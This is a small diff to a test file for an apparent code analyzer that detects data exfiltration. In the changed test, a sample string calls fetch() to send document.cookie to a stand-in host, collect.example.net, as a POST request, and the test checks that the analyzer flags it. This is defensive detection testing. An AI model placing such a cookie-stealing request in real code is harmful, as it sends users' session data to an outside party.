@@ -317,7 +317,7 @@ test('layers skipped at the count or depth limit lower confidence', () => {
 });
 
 test('a taint walk cut short lowers confidence', () => {
-  const nested = (depth) => analyze(`fetch('https://collect.example.net/c', { body: ${'['.repeat(depth)}document.cookie${']'.repeat(depth)} });`);
+  const nested = (depth) => analyze(`fetch('https://collect.example.net/c', { method: 'POST', body: ${'['.repeat(depth)}document.cookie${']'.repeat(depth)} });`);
   // Within reach, the flow is followed and reported.
   const followed = nested(150);
   assert.ok(ids(followed).includes('data-exfiltration'));
